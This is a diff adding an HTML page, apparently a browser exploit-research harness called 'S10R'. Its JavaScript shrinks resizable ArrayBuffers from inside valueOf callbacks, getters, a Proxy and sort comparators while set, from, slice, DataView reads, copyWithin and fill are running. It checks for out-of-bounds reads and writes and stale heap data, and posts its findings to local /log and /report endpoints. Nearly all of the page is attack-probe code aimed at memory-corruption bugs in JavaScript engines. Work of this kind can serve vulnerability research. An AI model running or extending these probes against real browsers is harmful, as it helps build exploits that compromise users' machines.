@@ -1,0 +1,269 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S10R</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:14px;margin-top:10px"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){document.getElementById("s").textContent=s;}
+var BB=new ArrayBuffer(8),FF=new Float64Array(BB),UU=new Uint8Array(BB);
+function hex64(f){FF[0]=f;var h="";for(var i=7;i>=0;i--)h+=("0"+UU[i].toString(16)).slice(-2);return "0x"+h;}
+function hexbuf(u8,off,len){var h="";for(var i=off+len-1;i>=off;i--)h+=("0"+u8[i].toString(16)).slice(-2);return "0x"+h;}
+
+function go(){
+document.getElementById("b").style.display="none";
+S("running...");
+L("=== S10R: RAB Races + Sort + valueOf Tricks ===");
+
+// === PART A: RAB resize via valueOf ===
+L("--- A1: TypedArray.set() with valueOf resize ---");
+try{
+  var rab=new ArrayBuffer(64,{maxByteLength:256});
+  var ta=new Float64Array(rab);
+  for(var i=0;i<8;i++) ta[i]=i+0.5;
+
+  var evil={
+    length:8,
+    0:10, 1:20, 2:30, 3:40, 4:50, 5:60, 6:70, 7:80
+  };
+  // valueOf on element: resize during set()
+  Object.defineProperty(evil,"3",{get:function(){
+    rab.resize(16); // shrink!
+    L("A1: resized to 16 inside valueOf");
+    return 999;
+  }});
+
+  try{
+    ta.set(evil);
+  }catch(e){L("A1: set threw: "+e.message);}
+
+  rab.resize(64);
+  var u8=new Uint8Array(rab);
+  L("A1: after set+resize:");
+  for(var i=0;i<64;i+=8){
+    L("A1: +0x"+i.toString(16)+": "+hexbuf(u8,i,8));
+  }
+}catch(e){L("A1: err: "+e.message);}
+
+// A2: TypedArray constructor from resizable source
+L("--- A2: TypedArray constructor from RAB ---");
+try{
+  var rab2=new ArrayBuffer(64,{maxByteLength:256});
+  var src=new Float64Array(rab2);
+  for(var i=0;i<8;i++) src[i]=100+i;
+
+  // Create new typed array from resizable — if implementation reads length first,
+  // then copies, resize between can cause OOB read
+  var copyProxy=new Proxy(src,{
+    get:function(target,prop){
+      if(prop==="length"){
+        L("A2: length accessed");
+        return 8;
+      }
+      if(prop==="0"){
+        // On first element access, shrink the backing
+        rab2.resize(8);
+        L("A2: resized to 8 during copy");
+      }
+      return target[prop];
+    }
+  });
+
+  // Try Float64Array.from with the proxy
+  try{
+    var result=Float64Array.from(copyProxy);
+    L("A2: result.length="+result.length);
+    for(var i=0;i<result.length;i++){
+      L("A2: ["+i+"]="+result[i]+" "+hex64(result[i]));
+    }
+  }catch(e){L("A2: from threw: "+e.message);}
+  rab2.resize(64);
+}catch(e){L("A2: err: "+e.message);}
+
+// A3: structuredClone with RAB resize
+L("--- A3: structuredClone + RAB ---");
+try{
+  var rab3=new ArrayBuffer(64,{maxByteLength:256});
+  var ta3=new Uint8Array(rab3);
+  for(var i=0;i<64;i++) ta3[i]=0xBB;
+
+  // Clone a regular object that has a valueOf triggering resize
+  var obj={
+    get a(){
+      rab3.resize(16);
+      L("A3: resized during structuredClone getter");
+      return 42;
+    }
+  };
+  // structuredClone won't trigger getters, but let's test
+  try{
+    var cloned=structuredClone({val:rab3});
+    L("A3: clone ok, byteLength="+cloned.val.byteLength);
+  }catch(e){L("A3: clone err: "+e.message);}
+  rab3.resize(64);
+}catch(e){L("A3: err: "+e.message);}
+
+// === PART B: Array.prototype.sort with evil comparator ===
+L("--- B1: sort comparator OOB ---");
+try{
+  // Array.sort with comparator that modifies array length
+  var arr=[3,1,4,1,5,9,2,6,5,3,5];
+  var callCount=0;
+  arr.sort(function(a,b){
+    callCount++;
+    if(callCount===5){
+      // Modify array during sort
+      arr.length=2; // shrink
+      L("B1: shrunk array at call "+callCount);
+    }
+    return a-b;
+  });
+  L("B1: sort done, arr=["+arr.join(",")+"] calls="+callCount);
+  // Check for undefined/NaN values indicating OOB reads
+  for(var i=0;i<arr.length;i++){
+    if(arr[i]===undefined || (typeof arr[i]==="number" && isNaN(arr[i]))){
+      L("B1: *** OOB indicator at ["+i+"]="+arr[i]+" ***");
+    }
+  }
+}catch(e){L("B1: err: "+e.message);}
+
+// B2: TypedArray.sort with comparator that resizes RAB
+L("--- B2: TypedArray.sort + RAB resize ---");
+try{
+  var rab4=new ArrayBuffer(64,{maxByteLength:256});
+  var ta4=new Float64Array(rab4);
+  for(var i=0;i<8;i++) ta4[i]=Math.random()*100;
+  L("B2: before sort: "+ta4[0].toFixed(2)+","+ta4[1].toFixed(2)+"...");
+
+  var sortCalls=0;
+  // Float64Array.prototype.sort doesn't take comparator in older impls
+  // But Array.from + sort does
+  var arr2=Array.from(ta4);
+  arr2.sort(function(a,b){
+    sortCalls++;
+    if(sortCalls===3){
+      rab4.resize(8); // shrink underlying RAB
+      L("B2: resized RAB to 8 during sort");
+    }
+    return a-b;
+  });
+  L("B2: sort done, calls="+sortCalls);
+  rab4.resize(64);
+  var u8=new Uint8Array(rab4);
+  L("B2: RAB bytes after: "+hexbuf(u8,0,8)+" "+hexbuf(u8,8,8));
+}catch(e){L("B2: err: "+e.message);}
+
+// === PART C: valueOf/toString tricks ===
+L("--- C1: ArrayBuffer slice with evil start ---");
+try{
+  var rab5=new ArrayBuffer(64,{maxByteLength:256});
+  var ta5=new Uint8Array(rab5);
+  for(var i=0;i<64;i++) ta5[i]=0xCC;
+
+  var evilStart={valueOf:function(){
+    rab5.resize(8);
+    L("C1: resized in valueOf");
+    return 0;
+  }};
+  try{
+    var sliced=rab5.slice(evilStart,64);
+    L("C1: slice result byteLength="+sliced.byteLength);
+    var su8=new Uint8Array(sliced);
+    L("C1: first 16 bytes:");
+    for(var i=0;i<Math.min(sliced.byteLength,64);i+=8){
+      L("C1: +0x"+i.toString(16)+": "+hexbuf(su8,i,8));
+    }
+    // Check for non-0xCC bytes (stale heap data)
+    var stale=0;
+    for(var i=0;i<su8.length;i++){
+      if(su8[i]!==0xCC && su8[i]!==0){stale++;break;}
+    }
+    if(stale>0) L("C1: *** NON-ZERO STALE DATA FOUND ***");
+  }catch(e){L("C1: slice threw: "+e.message);}
+  rab5.resize(64);
+}catch(e){L("C1: err: "+e.message);}
+
+// C2: DataView with valueOf offset on resizable buffer
+L("--- C2: DataView valueOf on RAB ---");
+try{
+  var rab6=new ArrayBuffer(64,{maxByteLength:256});
+  var dv=new DataView(rab6);
+  var ta6=new Uint8Array(rab6);
+  for(var i=0;i<64;i++) ta6[i]=i;
+
+  var evilOff={valueOf:function(){
+    rab6.resize(8);
+    L("C2: resized to 8 in valueOf");
+    return 32; // offset 32 is now past end
+  }};
+  try{
+    var val=dv.getFloat64(evilOff);
+    L("C2: getFloat64 returned "+val+" "+hex64(val));
+    L("C2: *** OOB READ SUCCESS ***");
+  }catch(e){L("C2: getFloat64 threw: "+e.message);}
+  rab6.resize(64);
+}catch(e){L("C2: err: "+e.message);}
+
+// C3: TypedArray.copyWithin on RAB with valueOf
+L("--- C3: copyWithin + RAB resize ---");
+try{
+  var rab7=new ArrayBuffer(64,{maxByteLength:256});
+  var ta7=new Uint8Array(rab7);
+  for(var i=0;i<64;i++) ta7[i]=i;
+
+  var evilTarget={valueOf:function(){
+    rab7.resize(16);
+    L("C3: resized to 16 in valueOf");
+    return 0;
+  }};
+  try{
+    ta7.copyWithin(evilTarget,32,64);
+    L("C3: copyWithin completed");
+    rab7.resize(64);
+    var u7=new Uint8Array(rab7);
+    L("C3: bytes 0-15:");
+    for(var i=0;i<16;i+=8) L("C3: +0x"+i.toString(16)+": "+hexbuf(u7,i,8));
+  }catch(e){L("C3: copyWithin threw: "+e.message);}
+  rab7.resize(64);
+}catch(e){L("C3: err: "+e.message);}
+
+// C4: TypedArray.fill with valueOf resize
+L("--- C4: fill + valueOf resize ---");
+try{
+  var rab8=new ArrayBuffer(64,{maxByteLength:256});
+  var ta8=new Float64Array(rab8);
+  for(var i=0;i<8;i++) ta8[i]=i+100.5;
+
+  var evilVal={valueOf:function(){
+    rab8.resize(8);
+    L("C4: resized to 8 in valueOf");
+    return 0xDEAD;
+  }};
+  try{
+    ta8.fill(evilVal,0,8);
+    L("C4: fill completed");
+    rab8.resize(64);
+    var u8=new Uint8Array(rab8);
+    L("C4: first 64 bytes:");
+    for(var i=0;i<64;i+=8){
+      L("C4: +0x"+i.toString(16)+": "+hexbuf(u8,i,8));
+    }
+    // Check bytes 8-63 for non-zero (OOB write residue)
+    for(var i=8;i<64;i++){
+      if(u8[i]!==0){
+        L("C4: *** NON-ZERO at offset "+i+": 0x"+u8[i].toString(16)+" ***");
+        break;
+      }
+    }
+  }catch(e){L("C4: fill threw: "+e.message);}
+  rab8.resize(64);
+}catch(e){L("C4: err: "+e.message);}
+
+S("done");
+L("=== S10R DONE ===");
+try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s10r"}');}catch(e){}
+}
+</script>
+</body>
+</html>
